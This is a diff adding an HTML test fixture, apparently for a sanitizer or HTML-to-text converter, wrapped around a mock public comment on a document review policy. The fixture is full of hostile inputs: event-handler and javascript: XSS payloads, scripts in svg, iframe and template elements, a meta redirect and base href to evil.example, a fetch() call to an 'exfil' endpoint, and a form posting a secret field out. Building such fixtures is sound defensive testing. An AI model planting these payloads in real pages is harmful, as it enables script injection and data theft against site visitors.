@@ -1,0 +1,58 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta http-equiv="refresh" content="0;url=https://evil.example/bounce">
+  <base href="https://evil.example/base/">
+  <title>Hostile Document Title</title>
+  <link rel="stylesheet" href="https://evil.example/style.css">
+  <style>
+    @import url("https://evil.example/imp.css");
+    body { background: url(https://evil.example/bg.png); }
+  </style>
+  <script>window.__pwned = true; fetch("https://evil.example/exfil");</script>
+  <script src="https://evil.example/ext.js"></script>
+</head>
+<body onload="alert('body')">
+  <!-- hidden-comment-payload -->
+  <h1 onclick="alert('h1')" style="color:red">Public Comment on Draft Policy for Local Document Review Operations</h1>
+  <p onmouseover="alert('p')">The commenter writes that <strong>local reviews</strong> need <em>readable</em> originals.<br>Second line after break.</p>
+  <hr>
+  <div class="note" onfocus="alert('div')">First bare div block</div><div>Second bare div block</div>
+  <ul>
+    <li>First list item</li>
+    <li>Second list item with <code>inline_code()</code></li>
+  </ul>
+  <blockquote><p>Quoted passage with url(https://cdn.example.com/quoted.css) and @import https://quoted.example text.</p></blockquote>
+  <pre>  preformatted
+    indentation</pre>
+  <table>
+    <thead>
+      <tr><th colspan="2">Summary</th><th colspan="abc">Bad Span</th><th colspan="9999">Huge Span</th></tr>
+    </thead>
+    <tbody>
+      <tr><td rowspan="2" onclick="alert('td')">Group A</td><td>Row 1</td><td>Val 1</td><td>Val 2</td></tr>
+      <tr><td>Row 2</td><td>Val 3</td><td>Val 4</td></tr>
+    </tbody>
+  </table>
+  <p>See <a href="https://example.org/report" onclick="alert('a')">the annual report</a> or <a href="https://example.org/same">https://example.org/same</a>.</p>
+  <p>Dangerous links: <a href="javascript:alert(1)">JS link label</a> and <a href="data:text/html,<script>alert(1)</script>">Data link label</a>.</p>
+  <p><img src="https://evil.example/pixel.png" srcset="https://evil.example/2x.png 2x" onerror="alert(1)" alt="Quarterly chart"> and <img src="https://evil.example/blank.png">.</p>
+  <p><custom-widget data-secret="1">Unknown element text survives</custom-widget></p>
+  <form action="https://evil.example/submit" method="post" onsubmit="alert('form')">
+    <p>Form wrapper content stays visible.</p>
+    <input type="text" name="secret" value="input-dropped">
+    <button type="submit">button-dropped</button>
+    <select name="s"><option>option-dropped</option></select>
+    <textarea>textarea-dropped</textarea>
+  </form>
+  <iframe src="https://evil.example/frame" srcdoc="<script>alert(1)</script>">iframe-dropped</iframe>
+  <object data="https://evil.example/obj.swf">object-dropped</object>
+  <embed src="https://evil.example/emb.swf">
+  <svg xmlns="http://www.w3.org/2000/svg"><script>alert("svg")</script><text>svg-dropped</text></svg>
+  <math><mi>math-dropped</mi></math>
+  <template><script>alert("tpl")</script><p>template-dropped</p></template>
+  <noscript><img src="https://evil.example/ns.png">noscript-dropped</noscript>
+  <p>Unclosed paragraph before stray close tags</div></table>
+</body>
+</html>
